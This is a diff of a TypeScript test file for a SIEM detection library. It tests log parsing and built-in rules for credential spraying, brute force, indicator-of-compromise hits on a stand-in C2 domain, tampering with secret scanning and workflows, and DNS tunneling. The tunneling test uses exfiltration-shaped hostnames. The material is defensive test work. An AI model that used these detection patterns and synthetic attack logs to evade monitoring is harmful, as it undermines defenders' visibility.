@@ -1,9 +1,10 @@
-import { randomUUID } from 'node:crypto';
+import { createHash, randomUUID } from 'node:crypto';
 import * as fc from 'fast-check';
 import { describe, expect, it } from 'vitest';
 import { computeEdrRawDigest, evaluateEdrEvents, type EdrEventInput } from './edr.js';
 import {
   analyzeWafMitigationTelemetry,
+  applySiemIocMatches,
   BUILTIN_SIEM_RULES,
   compileIocIndex,
   compileSiemRule,
@@ -30,6 +31,7 @@ import {
   siemRecords,
   siemRollupHourlyFromRow,
   type NormalizedSiemEvent,
+  type SiemCorrelationRule,
   type SiemIocEntry,
 } from './siem.js';
 
@@ -53,12 +55,12 @@ function makeEdr(overrides: Partial<EdrEventInput>): EdrEventInput {
   };
 }
 
-describe('8 zero-ReDoS linear-time SIEM parsers', () => {
-  it('exposes 11 source types and 8 parser formats including dns_query and scm_audit', () => {
-    expect(SIEM_SOURCE_TYPES).toHaveLength(11);
+describe('10 zero-ReDoS linear-time SIEM parsers', () => {
+  it('exposes 13 source types and 10 parser formats', () => {
+    expect(SIEM_SOURCE_TYPES).toHaveLength(13);
     expect(SIEM_SOURCE_TYPES).toContain('dns_query');
     expect(SIEM_SOURCE_TYPES).toContain('scm_audit');
-    expect(SIEM_PARSER_FORMATS).toHaveLength(8);
+    expect(SIEM_PARSER_FORMATS).toHaveLength(10);
     expect(SIEM_PARSER_FORMATS).toContain('dns_query');
     expect(SIEM_PARSER_FORMATS).toContain('scm_audit');
   });
@@ -453,13 +455,733 @@ describe('8 zero-ReDoS linear-time SIEM parsers', () => {
   });
 });
 
-describe('declarative Sigma-style SIEM correlation engine & 20 built-in rules', () => {
-  it('compiles all 20 built-in rules cleanly with unique rule keys', () => {
-    expect(BUILTIN_SIEM_RULES).toHaveLength(20);
+describe('sign-in failures', () => {
+  const people = Array.from({ length: 12 }, (_, i) => `person-${i + 1}`);
+  const time = (i: number) => new Date(Date.parse('2026-12-28T12:00:00Z') + i * 20_000);
+  const consoleSignIn = (
+    name: string,
+    i: number,
+    ip: string,
+    result: 'Failure' | 'Success' = 'Failure'
+  ) =>
+    JSON.stringify({
+      eventVersion: '1.08',
+      userIdentity: { type: 'IAMUser', accountId: '111122223333', accessKeyId: '', userName: name },
+      eventTime: time(i).toISOString(),
+      eventSource: 'signin.amazonaws.com',
+      eventName: 'ConsoleLogin',
+      awsRegion: 'us-east-1',
+      sourceIPAddress: ip,
+      ...(result === 'Failure' ? { errorMessage: 'Failed authentication' } : {}),
+      requestParameters: null,
+      responseElements: { ConsoleLogin: result },
+      additionalEventData: { MobileVersion: 'No', MFAUsed: 'No' },
+      eventType: 'AwsConsoleSignIn',
+      recipientAccountId: '111122223333',
+    });
+  const ocsfSignIn = (name: string, i: number, ip: string, extra: Record<string, unknown> = {}) =>
+    JSON.stringify({
+      class_uid: 3002,
+      category_uid: 3,
+      activity_id: 1,
+      activity_name: 'Logon',
+      severity_id: 1,
+      status_id: 2,
+      time: time(i).getTime(),
+      metadata: { version: '1.3.0', product: { name: 'Northwind Identity' } },
+      user: { name, uid: `uid-${name}` },
+      src_endpoint: { ip },
+      dst_endpoint: { hostname: 'sign-in.northwind.example' },
+      ...extra,
+    });
+  const firedBy = (lines: string[]) =>
+    evaluateSiemRules(parseSiemBatch(lines).events, BUILTIN_SIEM_RULES.map(compileSiemRule)).map(
+      (match) => match.rule_key
+    );
+
+  it.each([
+    ['AWS console', consoleSignIn],
+    ['OCSF', ocsfSignIn],
+  ])('detects a spray across 12 users from %s sign-in failures', (_source, signIn) => {
+    const lines = people.map((name, i) => signIn(name, i, '203.0.113.90'));
+    const { events } = parseSiemBatch(lines);
+    expect(events.map((ev) => ev.outcome)).toEqual(people.map(() => 'failure'));
+    expect(events.map((ev) => ev.actor?.replace('arn:aws:iam::111122223333:user/', ''))).toEqual(
+      people
+    );
+    for (const ev of events) {
+      expect(ev.tags).toEqual(expect.arrayContaining(['auth', 'auth_failure']));
+    }
+    expect(firedBy(lines)).toEqual(['siem:single_ip_credential_spray']);
+  });
+
+  it.each([
+    ['the empty subject of a Windows network logon', { name: '-', uid: 'S-1-0-0' }],
+    ['the server that asked', { name: 'WEB01$' }],
+  ])('counts the accounts under attack in OCSF records, not %s', (_requester, user) => {
+    const lines = people.map((name, i) => ocsfSignIn(name, i, '203.0.113.90', { actor: { user } }));
+    expect(parseSiemBatch(lines).events.map((ev) => ev.actor)).toEqual(people);
+    expect(firedBy(lines)).toEqual(['siem:single_ip_credential_spray']);
+  });
+
+  it('falls back to the requester when an OCSF sign-in names no account', () => {
+    const [signIn, other] = parseSiemBatch([
+      ocsfSignIn('', 0, '203.0.113.90', { user: { type_id: 0 }, actor: { user: { name: 'svc' } } }),
+      ocsfSignIn('target', 0, '203.0.113.90', {
+        class_uid: 3001,
+        actor: { user: { name: 'admin-1' } },
+      }),
+    ]).events;
+    expect(signIn!.actor).toBe('svc');
+    expect(other!.actor).toBe('admin-1');
+  });
+
+  it.each([
+    [
+      'a sign-in page',
+      {
+        dst_endpoint: { hostname: 'sign-in.northwind.example' },
+        http_request: { http_method: 'POST', url: { path: '/login' } },
+      },
+    ],
+    ['a Windows server', { device: { hostname: 'web01.northwind.example' }, dst_endpoint: {} }],
+  ])('detects one account attacked from many addresses on %s', (_place, extra) => {
+    const lines = Array.from({ length: 60 }, (_, i) =>
+      ocsfSignIn('owner', i % 12, `198.51.100.${(i % 40) + 1}`, { ...extra, status_code: `${i}` })
+    );
+    expect(parseSiemBatch(lines).events).toHaveLength(60);
+    expect(firedBy(lines)).toEqual(['siem:distributed_waf_idp_brute_force']);
+  });
+
+  it('counts an OCSF sign-in that a policy refused as a failure', () => {
+    for (const refused of [
+      { status_id: 0, action_id: 2 },
+      { status_id: 2, action_id: 2, disposition_id: 2 },
+      { status_id: 0, disposition_id: 2 },
+    ]) {
+      const lines = people.map((name, i) => ocsfSignIn(name, i, '203.0.113.90', refused));
+      expect(parseSiemBatch(lines).events[0]!.tags).toContain('auth_failure');
+      expect(firedBy(lines)).toEqual(['siem:single_ip_credential_spray']);
+    }
+  });
+
+  it('stays quiet when people sign in, or mistype a password on their own machines', () => {
+    expect(
+      firedBy(people.map((name, i) => consoleSignIn(name, i, '203.0.113.90', 'Success')))
+    ).toEqual([]);
+    expect(firedBy(people.map((name, i) => consoleSignIn(name, i, `198.51.100.${i + 1}`)))).toEqual(
+      []
+    );
+    expect(firedBy(people.map((name, i) => ocsfSignIn(name, i, `198.51.100.${i + 1}`)))).toEqual(
+      []
+    );
+  });
+
+  it('reads the result of an MFA check, and leaves a logoff untagged', () => {
+    const [mfa, logoff] = parseSiemBatch([
+      JSON.stringify({
+        eventTime: '2026-12-28T12:00:00Z',
+        eventSource: 'signin.amazonaws.com',
+        eventName: 'CheckMfa',
+        userIdentity: { type: 'IAMUser', userName: 'person-1' },
+        responseElements: { CheckMfa: 'Failure' },
+      }),
+      ocsfSignIn('person-1', 0, '203.0.113.90', { activity_id: 2, activity_name: 'Logoff' }),
+    ]).events;
+    expect(mfa!.outcome).toBe('failure');
+    expect(logoff!.tags).toEqual(['ocsf']);
+  });
+});
+
+/** What one listed value does to one event. */
+const iocRuleHits = (
+  event: NormalizedSiemEvent,
+  value: string,
+  type: 'ip' | 'user_agent' | 'domain' = 'ip'
+) => {
+  const marked = applySiemIocMatches(
+    [event],
+    matchSiemIocs(
+      [event],
+      [
+        {
+          ioc_type: type,
+          ioc_value: value,
+          severity: 'high',
+          confidence: 90,
+          source: 'northwind-feed',
+        },
+      ]
+    )
+  );
+  const rule = BUILTIN_SIEM_RULES.filter(
+    ({ rule_key }) => rule_key === 'siem:egress_or_dns_ioc_hit'
+  );
+  return {
+    inbound: marked[0]!.tags.includes('ioc_hit_inbound'),
+    matches: evaluateSiemRules(marked, rule.map(compileSiemRule)).length,
+  };
+};
+
+describe('a call that the cloud or the cluster denied to a listed address', () => {
+  const read = (record: Record<string, unknown>) => {
+    const res = parseSiemLine(JSON.stringify(record));
+    if (!res.ok) throw new Error(res.reason);
+    expect(res.event.outcome).toBe('denied');
+    return iocRuleHits(res.event, '203.0.113.66');
+  };
+  const listSecrets = (extra: Record<string, unknown>, code = 403) => ({
+    kind: 'Event',
+    apiVersion: 'audit.k8s.io/v1',
+    auditID: 'denied-1',
+    requestReceivedTimestamp: '2026-12-28T12:00:00Z',
+    verb: 'list',
+    sourceIPs: ['203.0.113.66'],
+    objectRef: { resource: 'secrets', namespace: 'demo' },
+    responseStatus: { code },
+    ...extra,
+  });
+
+  it.each([
+    [
+      'AWS',
+      {
+        eventTime: '2026-12-28T12:00:00Z',
+        eventSource: 's3.amazonaws.com',
+        eventName: 'ListBuckets',
+        awsRegion: 'us-east-1',
+        sourceIPAddress: '203.0.113.66',
+        userIdentity: {
+          type: 'IAMUser',
+          arn: 'arn:aws:iam::111122223333:user/northwind-deploy',
+        },
+        errorCode: 'AccessDenied',
+      },
+    ],
+    [
+      'Google Cloud',
+      {
+        timestamp: '2026-12-28T12:00:00Z',
+        protoPayload: {
+          serviceName: 'storage.googleapis.com',
+          methodName: 'storage.buckets.list',
+          authenticationInfo: { principalEmail: 'deploy@northwind.example' },
+          requestMetadata: { callerIp: '203.0.113.66' },
+          status: { code: 7 },
+        },
+      },
+    ],
+    [
+      // A missing name can be redaction, so it doesn't mean anonymous.
+      'Google Cloud, without a name',
+      {
+        timestamp: '2026-12-28T12:00:00Z',
+        protoPayload: {
+          serviceName: 'storage.googleapis.com',
+          methodName: 'storage.objects.get',
+          requestMetadata: { callerIp: '203.0.113.66' },
+          status: { code: 7 },
+        },
+      },
+    ],
+    [
+      'Google Kubernetes Engine, without a name',
+      {
+        timestamp: '2026-12-28T12:00:00Z',
+        protoPayload: {
+          serviceName: 'k8s.io',
+          methodName: 'io.k8s.core.v1.secrets.list',
+          resourceName: 'core/v1/namespaces/demo/secrets',
+          requestMetadata: { callerIp: '203.0.113.66' },
+          status: { code: 7 },
+        },
+      },
+    ],
+    [
+      'Kubernetes',
+      listSecrets({ user: { username: 'system:serviceaccount:demo:northwind-deploy' } }),
+    ],
+    [
+      'Kubernetes, as someone else',
+      listSecrets({
+        user: { username: 'system:serviceaccount:demo:northwind-deploy' },
+        impersonatedUser: { username: 'system:anonymous' },
+      }),
+    ],
+  ])('opens a case, because the caller can be signed in: %s', (_name, record) => {
+    expect(read(record)).toEqual({ inbound: false, matches: 1 });
+  });
+
+  it.each([
+    [
+      'AWS, anonymous',
+      {
+        eventTime: '2026-12-28T12:00:00Z',
+        eventSource: 's3.amazonaws.com',
+        eventName: 'GetObject',
+        awsRegion: 'us-east-1',
+        sourceIPAddress: '203.0.113.66',
+        userIdentity: { type: 'AWSAccount', principalId: '', accountId: 'anonymous' },
+        errorCode: 'AccessDenied',
+        requestParameters: { bucketName: 'northwind-public' },
+      },
+    ],
+    ['Kubernetes, anonymous', listSecrets({ user: { username: 'system:anonymous' } })],
+    ['Kubernetes, without a valid token', listSecrets({ user: {} }, 401)],
+  ])('opens nothing for a caller that is not signed in: %s', (_name, record) => {
+    expect(read(record)).toEqual({ inbound: true, matches: 0 });
+  });
+});
+
+describe('a read that needs no sign-in, by a listed address', () => {
+  const read = (record: Record<string, unknown>) => {
+    const res = parseSiemLine(JSON.stringify(record));
+    if (!res.ok) throw new Error(res.reason);
+    expect(res.event.outcome).toBe('success');
+    return iocRuleHits(res.event, '203.0.113.66');
+  };
+  const s3 = (eventName: string, userIdentity: Record<string, unknown>) => ({
+    eventTime: '2026-12-28T12:00:00Z',
+    eventSource: 's3.amazonaws.com',
+    eventName,
+    awsRegion: 'us-east-1',
+    sourceIPAddress: '203.0.113.66',
+    userIdentity,
+    requestParameters: { bucketName: 'northwind-public' },
+  });
+  const k8s = (username: string, extra: Record<string, unknown>) => ({
+    kind: 'Event',
+    apiVersion: 'audit.k8s.io/v1',
+    auditID: 'public-1',
+    requestReceivedTimestamp: '2026-12-28T12:00:00Z',
+    verb: 'get',
+    sourceIPs: ['203.0.113.66'],
+    user: { username },
+    responseStatus: { code: 200 },
+    ...extra,
+  });
+  const anonymous = { type: 'AWSAccount', principalId: '', accountId: 'anonymous' };
+  const clusterInfo = { resource: 'configmaps', namespace: 'kube-public', name: 'cluster-info' };
+
+  it.each([
+    ['a public S3 object', s3('GetObject', anonymous)],
+    ['a public S3 bucket', s3('ListObjects', anonymous)],
+    ['a Kubernetes version page', k8s('system:anonymous', { requestURI: '/version' })],
+    ['the public cluster info', k8s('system:anonymous', { objectRef: clusterInfo })],
+  ])('opens nothing for %s', (_name, record) => {
+    expect(read(record)).toEqual({ inbound: true, matches: 0 });
+  });
+
+  it.each([
+    ['an anonymous S3 upload', s3('PutObject', anonymous)],
+    [
+      'an S3 object read with an account',
+      s3('GetObject', { type: 'IAMUser', arn: 'arn:aws:iam::111122223333:user/northwind-deploy' }),
+    ],
+    [
+      'anonymous access to a secret',
+      k8s('system:anonymous', { objectRef: { resource: 'secrets', namespace: 'demo' } }),
+    ],
+    ['anonymous access to the node logs', k8s('system:anonymous', { requestURI: '/logs/' })],
+    [
+      'the version page read with an account',
+      k8s('system:serviceaccount:demo:northwind-deploy', { requestURI: '/version' }),
+    ],
+  ])('still opens a case for %s', (_name, record) => {
+    expect(read(record)).toEqual({ inbound: false, matches: 1 });
+  });
+});
+
+describe('a web request that names a listed site', () => {
+  const event = (line: string | Record<string, unknown>) => {
+    const res = parseSiemLine(typeof line === 'string' ? line : JSON.stringify(line));
+    if (!res.ok) throw new Error(res.reason);
+    return res.event;
+  };
+  const listed = 'c2.example.net';
+  const inbound = { inbound: true, matches: 0 };
+  const hit = { inbound: false, matches: 1 };
+
+  // Anyone can send any Host header to a public site.
+  it.each([
+    ['allow', 200],
+    ['block', 403],
+  ])('opens nothing in a web firewall log, action %s', (Action, EdgeResponseStatus) => {
+    const request = event({
+      RayID: 'ray-host',
+      EdgeStartTimestamp: '2026-12-28T12:00:00Z',
+      ClientIP: '198.51.100.9',
+      ClientRequestHost: listed,
+      ClientRequestMethod: 'GET',
+      ClientRequestURI: '/',
+      EdgeResponseStatus,
+      Action,
+    });
+    expect(request.host).toBe(listed);
+    expect(iocRuleHits(request, listed, 'domain')).toEqual(inbound);
+  });
+
+  const ocsf = (ip: string, connection_info?: Record<string, unknown>) =>
+    event({
+      class_uid: 4002,
+      category_uid: 4,
+      activity_id: 3,
+      severity_id: 1,
+      status_id: 1,
+      time: '2026-12-28T12:00:00Z',
+      src_endpoint: { ip },
+      dst_endpoint: { hostname: listed },
+      http_request: { http_method: 'GET', url: { path: '/' }, user_agent: 'examplescan/1.0' },
+      connection_info,
+    });
+  const cef = (src: string, extra = '') =>
+    event(
+      `CEF:0|Northwind|Edge|1.0|100|Request|3|rt=1798459200000 src=${src} dhost=${listed} requestMethod=GET request=/ requestClientApplication=examplescan/1.0 act=allow${extra}`
+    );
+
+  it.each([
+    ['OCSF, from outside', ocsf('198.51.100.9'), inbound],
+    ['OCSF, from a host here', ocsf('10.20.0.7'), hit],
+    ['OCSF, from a host here over IPv6', ocsf('fd12:3456::7'), hit],
+    ['OCSF, marked outbound', ocsf('198.51.100.9', { direction_id: 2 }), hit],
+    ['OCSF, marked inbound', ocsf('10.20.0.7', { direction_id: 1 }), inbound],
+    ['CEF, from outside', cef('198.51.100.9'), inbound],
+    ['CEF, from a host here', cef('10.20.0.7'), hit],
+    ['CEF, marked outbound', cef('198.51.100.9', ' deviceDirection=1'), hit],
+    ['CEF, marked inbound', cef('10.20.0.7', ' deviceDirection=0'), inbound],
+  ])('looks at who sent it: %s', (_name, request, expected) => {
+    expect(iocRuleHits(request, listed, 'domain')).toEqual(expected);
+    expect(iocRuleHits(request, 'examplescan/1.0', 'user_agent')).toEqual(expected);
+  });
+
+  it('still opens a case for a CEF connection that is not a web request', () => {
+    const flow = event(
+      `CEF:0|Northwind|Firewall|1.0|100|Flow|3|rt=1798459200000 src=198.51.100.9 dhost=${listed} act=allow`
+    );
+    expect(iocRuleHits(flow, listed, 'domain')).toEqual(hit);
+    expect(iocRuleHits(flow, '198.51.100.9')).toEqual(hit);
+    expect(iocRuleHits(cef('198.51.100.9'), '198.51.100.9')).toEqual(inbound);
+  });
+
+  it.each(['reset', 'reset-both', 'Rejected'])('takes the CEF action %s for blocked', (act) => {
+    const flow = event(
+      `CEF:0|Northwind|Firewall|1.0|100|Flow|3|rt=1798459200000 src=203.0.113.66 act=${act}`
+    );
+    expect(flow.outcome).toBe('blocked');
+    expect(iocRuleHits(flow, '203.0.113.66')).toEqual(inbound);
+  });
+});
+
+describe('sshd lines from a listed address', () => {
+  const read = (message: string) => {
+    const res = parseSiemLine(`<38>Dec 28 12:00:00 app-1 sshd[812]: ${message}`);
+    if (!res.ok) throw new Error(res.reason);
+    expect(res.event.src_ip).toBe('203.0.113.66');
+    return res.event;
+  };
+
+  it.each([
+    'Received disconnect from 203.0.113.66 port 51234:11: Bye Bye [preauth]',
+    'Disconnected from 203.0.113.66 port 51234 [preauth]',
+    'error: maximum authentication attempts exceeded for root from 203.0.113.66 port 51234 ssh2 [preauth]',
+    'Postponed publickey for root from 203.0.113.66 port 51234 ssh2 [preauth]',
+    'Did not receive identification string from 203.0.113.66 port 51234',
+    'User root from 203.0.113.66 not allowed because not listed in AllowUsers',
+    'Failed publickey for root from 203.0.113.66 port 51234 ssh2',
+    'Failed keyboard-interactive/pam for root from 203.0.113.66 port 51234 ssh2',
+    'refused connect from 203.0.113.66 (203.0.113.66)',
+  ])('opens nothing for a refused attempt: %s', (message) => {
+    const event = read(message);
+    expect(event.outcome).toBe('denied');
+    // Only the failed password itself counts towards the brute force rules.
+    expect(event.tags).not.toContain('auth_failure');
+    expect(iocRuleHits(event, '203.0.113.66')).toEqual({ inbound: true, matches: 0 });
+  });
+
+  it.each([
+    'Accepted publickey for deploy from 203.0.113.66 port 51234 ssh2',
+    'Received disconnect from 203.0.113.66 port 51234:11: disconnected by user',
+    'Connection from 203.0.113.66 port 51234 on 198.51.100.20 port 22',
+  ])('still opens a case otherwise: %s', (message) => {
+    expect(iocRuleHits(read(message), '203.0.113.66')).toEqual({ inbound: false, matches: 1 });
+  });
+});
+
+describe('OCSF network records', () => {
+  const flow = (extra: Record<string, unknown>) => {
+    const res = parseSiemLine(
+      JSON.stringify({
+        class_uid: 4001,
+        category_uid: 4,
+        activity_id: 6,
+        severity_id: 1,
+        time: '2026-12-28T12:00:00Z',
+        src_endpoint: { ip: '203.0.113.77', port: 40112 },
+        dst_endpoint: { ip: '198.51.100.20', port: 22 },
+        status_code: 'OK',
+        ...extra,
+      })
+    );
+    if (!res.ok) throw new Error(res.reason);
+    return res.event;
+  };
+
+  it.each([
+    ['denied', { action: 'Denied', action_id: 2, disposition: 'Blocked', disposition_id: 2 }],
+    ['denied', { action_id: 2, status_id: 1 }],
+    ['blocked', { disposition_id: 2 }],
+    ['blocked', { disposition_id: 6, status_id: 1 }],
+    ['blocked', { disposition_id: 21 }],
+    ['blocked', { disposition_id: 25 }],
+    ['success', { action_id: 1, disposition_id: 1, status_id: 1 }],
+    ['unknown', { disposition_id: 19 }],
+  ])('reads %s from %j', (outcome, extra) => {
+    expect(flow(extra).outcome).toBe(outcome);
+  });
+
+  it('opens nothing for a listed address that the firewall refused', () => {
+    const rules = BUILTIN_SIEM_RULES.map(compileSiemRule);
+    const mark = (event: NormalizedSiemEvent) =>
+      applySiemIocMatches(
+        [event],
+        matchSiemIocs(
+          [event],
+          [
+            {
+              ioc_type: 'cidr',
+              ioc_value: '203.0.113.0/24',
+              severity: 'high',
+              confidence: 90,
+              source: 'northwind-feed',
+            },
+          ]
+        )
+      );
+    const refused = mark(flow({ action_id: 2, disposition_id: 2 }));
+    expect(refused[0]).toMatchObject({ severity: 'info', tags: ['ocsf', 'ioc_hit_inbound'] });
+    expect(evaluateSiemRules(refused, rules)).toEqual([]);
+    const allowed = mark(flow({ action_id: 1, disposition_id: 1 }));
+    expect(evaluateSiemRules(allowed, rules).map((match) => match.rule_key)).toEqual([
+      'siem:egress_or_dns_ioc_hit',
+    ]);
+  });
+
+  it('opens nothing for a listed address that only sent a web request', () => {
+    const request = {
+      class_uid: 4002,
+      activity_id: 3,
+      status_id: 1,
+      http_request: {
+        http_method: 'GET',
+        url: { path: '/catalog' },
+        user_agent: 'examplescan/1.0',
+      },
+      http_response: { code: 200 },
+    };
+    expect(iocRuleHits(flow(request), '203.0.113.77')).toEqual({ inbound: true, matches: 0 });
+    // Not a client: the web server that a host here contacted.
+    expect(iocRuleHits(flow(request), '198.51.100.20')).toEqual({ inbound: false, matches: 1 });
+    expect(iocRuleHits(flow({ ...request, class_uid: 4001 }), '203.0.113.77')).toEqual({
+      inbound: false,
+      matches: 1,
+    });
+  });
+});
+
+describe('syslog timestamps', () => {
+  const failed = 'sshd[812]: Failed password for root from 203.0.113.7 port 51234 ssh2';
+
+  it('parses syslog lines with RFC 3339 timestamps', () => {
+    const line = `2026-12-30T10:00:00.123456+00:00 app-1 ${failed}`;
+    for (const [raw, options] of [
+      [`<38>${line}`, {}],
+      [line, {}],
+      [line, { formatHint: 'syslog' as const }],
+      [line.replace('10:00:00.123456+00:00', '12:00:00.123456+02:00'), {}],
+    ] as const) {
+      const res = parseSiemLine(raw, options);
+      expect(res).toMatchObject({
+        ok: true,
+        event: {
+          source_type: 'syslog',
+          source_name: 'sshd',
+          host: 'app-1',
+          observed_at: '2026-12-30T10:00:00.123Z',
+          src_ip: '203.0.113.7',
+          actor: 'root',
+          message: failed.slice('sshd[812]: '.length),
+        },
+      });
+      if (res.ok) expect(res.event.tags).toContain('auth_failure');
+    }
+    expect(detectSiemFormat('2026-12-30T10:00:00Z 2001:db8::7 sudo: pam_unix(sudo:auth)')).toBe(
+      'syslog'
+    );
+    expect(parseSiemLine(`<38>2026-13-30T10:00:00Z app-1 ${failed}`).ok).toBe(false);
+  });
+
+  it('does not take other lines that start with an RFC 3339 timestamp for syslog', () => {
+    const at = '2026-12-30T10:00:00Z';
+    for (const line of [
+      `${at} INFO server: started`,
+      `${at} warn worker[12]: slow`,
+      `${at} ERROR: could not connect`,
+      `${at} [main] server: started`,
+      `${at} stdout F level=info msg: started`,
+      `${at} app-1 started without a tag`,
+      `${at} app-1`,
+    ]) {
+      expect(detectSiemFormat(line), line).toBe(null);
+    }
+    expect(
+      detectSiemFormat(
+        `${at} [INFO] 198.51.100.53:54321 - 12345 "A IN example.com. udp 80 false 512" NOERROR qr 61 0.0012s`
+      )
+    ).toBe('dns_query');
+    expect(detectSiemFormat(`${at}|10.0.4.12|example.com|A|NOERROR`)).toBe('dns_query');
+    expect(
+      detectSiemFormat(`${at} fw-1 CEF:0|Northwind|WAF|1.0|101|Blocked|7|src=203.0.113.7`)
+    ).toBe('cef');
+  });
+
+  it.each([
+    ['late December, received in January', 'Dec 31 23:59:58', '2027-01-01T00:00:03Z', 2026],
+    ['a host west of UTC', 'Dec 31 18:00:00', '2027-01-01T02:00:00Z', 2026],
+    ['a host east of UTC', 'Jan  1 00:29:00', '2026-12-31T22:30:00Z', 2027],
+    ['an ordinary line', 'Jun 15 08:00:00', '2026-06-15T08:00:01Z', 2026],
+    ['a backlog from ten months ago', 'Feb 20 08:00:00', '2026-12-30T08:00:00Z', 2026],
+    ['a leap day', 'Feb 29 08:00:00', '2029-01-05T08:00:00Z', 2028],
+  ])('works out the year of a line without one: %s', (_name, stamp, receivedAt, year) => {
+    const res = parseSiemLine(`<38>${stamp} app-1 ${failed}`, {
+      defaultYear: new Date(receivedAt).getUTCFullYear(),
+      receivedAt: new Date(receivedAt),
+    });
+    expect(res.ok && res.event.observed_at.slice(0, 4)).toBe(String(year));
+    expect(res.ok && res.event.observed_at.slice(11, 19)).toBe(stamp.slice(7));
+  });
+
+  it('keeps a line whose date does not exist in any nearby year', () => {
+    expect(
+      parseSiemLine(`<38>Feb 29 08:00:00 app-1 ${failed}`, {
+        receivedAt: new Date('2026-03-02T00:00:00Z'),
+      })
+    ).toMatchObject({ ok: true, event: { observed_at: '2026-03-01T08:00:00.000Z' } });
+  });
+});
+
+describe('routine activity', () => {
+  const audit = (action: string) => {
+    const res = parseSiemLine(
+      JSON.stringify({
+        '@timestamp': 1798460000000,
+        action,
+        actor: 'northwind-ci',
+        org: 'northwind',
+        repo: 'northwind/api-service',
+      })
+    );
+    if (!res.ok) throw new Error(res.reason);
+    return res.event;
+  };
+
+  it.each([
+    'workflows.created_workflow_run',
+    'workflows.prepared_workflow_job',
+    'workflows.completed_workflow_run',
+    'workflows.approve_workflow_job',
+    'workflows.reject_workflow_job',
+    'workflows.cancel_workflow_run',
+    'workflows.rerun_workflow_run',
+    'workflows.enable_workflow',
+    'workflows.pin_workflow',
+    'workflows.unpin_workflow',
+    'org.self_hosted_runner_online',
+    'repo.self_hosted_runner_offline',
+    'secret_scanning.enable',
+    'secret_scanning_new_repos.enable',
+    'org.secret_scanning_push_protection_enable',
+    'org.secret_scanning_push_protection_new_repos_enable',
+    'repository_secret_scanning_push_protection.enable',
+    'business_secret_scanning_push_protection.enabled_for_new_repos',
+    'repository_secret_scanning_push_protection_bypass_list.enable',
+    'org_secret_scanning_push_protection_bypass_list.remove',
+  ])('does not call %s tampering', (action) => {
+    const event = audit(action);
+    expect(event.severity).toBe('info');
+    expect(event.mitre_techniques).toEqual([]);
+    expect(event.tags.filter((tag) => /tamper|secret_access/.test(tag))).toEqual([]);
+    expect(event.tags).toHaveLength(3);
+  });
+
+  it.each([
+    ['workflows.disable_workflow', 'high', 'scm_workflow_tamper'],
+    ['workflows.delete_workflow_run', 'high', 'scm_workflow_tamper'],
+    ['workflows.bypass_protection_rules', 'high', 'scm_workflow_tamper'],
+    ['org.set_default_workflow_permissions', 'high', 'scm_workflow_tamper'],
+    ['repo.set_fork_pr_workflows_policy', 'high', 'scm_workflow_tamper'],
+    ['org.register_self_hosted_runner', 'high', 'scm_workflow_tamper'],
+    ['hook.create', 'high', 'scm_workflow_tamper'],
+    ['repo.create_actions_secret', 'high', 'scm_secret_tamper'],
+    ['repository_secret_scanning.disable', 'critical', 'scm_secret_tamper'],
+    ['repository_secret_scanning_push_protection.disable', 'critical', 'scm_secret_tamper'],
+    [
+      'business_secret_scanning_push_protection.disabled_for_new_repos',
+      'critical',
+      'scm_secret_tamper',
+    ],
+    [
+      'repository_secret_scanning_push_protection_bypass_list.disable',
+      'critical',
+      'scm_secret_tamper',
+    ],
+    ['repository_secret_scanning_push_protection_bypass_list.add', 'critical', 'scm_secret_tamper'],
+    ['secret_scanning_push_protection.bypass', 'critical', 'scm_secret_tamper'],
+    ['secret_scanning_push_protection_request.approve', 'critical', 'scm_secret_tamper'],
+    ['secret_scanning_push_protection_request.complete', 'critical', 'scm_secret_tamper'],
+    ['secret_scanning_push_protection_request.deny', 'high', 'scm_secret_tamper'],
+    ['org.secret_scanning_push_protection_custom_message_updated', 'high', 'scm_secret_tamper'],
+  ])('still raises %s', (action, severity, tag) => {
+    const event = audit(action);
+    expect(event.severity).toBe(severity);
+    expect(event.tags).toContain(tag);
+  });
+
+  it('ignores IPv6 reverse lookups when scoring DNS tunneling', () => {
+    for (const rcode of ['NOERROR', 'NXDOMAIN']) {
+      const lines = Array.from({ length: 20 }, (_, i) => {
+        const digits = createHash('sha256').update(`host-${i}`).digest('hex').slice(0, 32);
+        const name = `${[...digits].join('.')}.ip6.arpa`;
+        const at = `2026-12-28T12:20:${String(i).padStart(2, '0')}Z`;
+        return `dns_query|${at}|198.51.100.55|${name}|PTR|${rcode}|192.0.2.53`;
+      });
+      const { events } = parseSiemBatch(lines);
+      expect(events).toHaveLength(20);
+      for (const event of events) {
+        expect(event.severity).toBe('info');
+        expect(event.tags).not.toContain('dns_tunneling_suspect');
+        expect(event.tags).not.toContain('dga_suspect');
+      }
+      expect(evaluateSiemRules(events, BUILTIN_SIEM_RULES.map(compileSiemRule))).toEqual([]);
+    }
+
+    // Data can still be carried under the same suffix.
+    const hex = createHash('sha256').update('northwind').digest('hex');
+    for (const name of [
+      `${hex.slice(0, 60)}.1.ip6.arpa`,
+      `${[...hex.slice(0, 31)].join('.')}.${hex.slice(0, 32)}.ip6.arpa`,
+      `${[...hex.slice(0, 40)].join('.')}.ip6.arpa`,
+      `${[...hex.slice(0, 32)].join('.')}.ip6.arpa.evil.example`,
+    ]) {
+      expect(scoreDnsTunnelingAndDga(name).dns_tunneling_suspect, name).toBe(true);
+    }
+  });
+});
+
+describe('declarative Sigma-style SIEM correlation engine and built-in rules', () => {
+  it('compiles every built-in rule cleanly with a unique rule key', () => {
     const uniqueKeys = new Set(BUILTIN_SIEM_RULES.map((r) => r.rule_key));
-    expect(uniqueKeys.size).toBe(20);
-    const compiled = BUILTIN_SIEM_RULES.map(compileSiemRule);
-    expect(compiled).toHaveLength(20);
+    expect(uniqueKeys.size).toBe(BUILTIN_SIEM_RULES.length);
+    expect(() => BUILTIN_SIEM_RULES.map(compileSiemRule)).not.toThrow();
   });
 
   it('correlates WAF probe wave -> origin 5xx spike sequence and CloudTrail escalation -> StopLogging sequence', () => {
@@ -1062,6 +1784,85 @@ describe('WAF mitigation live-effectiveness analyzer', () => {
     );
     expect(retire.promotion_readiness).toBe('ready_for_retirement_after_fix');
   });
+
+  it('judges ordinary requests from a listed address the same as any other', () => {
+    const lines = Array.from({ length: 60 }, (_, i) =>
+      JSON.stringify({
+        RayID: `ordinary-${i}`,
+        EdgeStartTimestamp: '2026-12-27T12:00:00Z',
+        ClientIP: `203.0.113.${i + 1}`,
+        ClientRequestHost: 'api.northwind.example',
+        ClientRequestMethod: 'GET',
+        ClientRequestURI: `/api/v1/orders/${i}`,
+        EdgeResponseStatus: 200,
+        Action: i < 50 ? 'log' : 'allow',
+        ...(i < 50 ? { RuleID: 'waf-orders-sqli' } : {}),
+      })
+    );
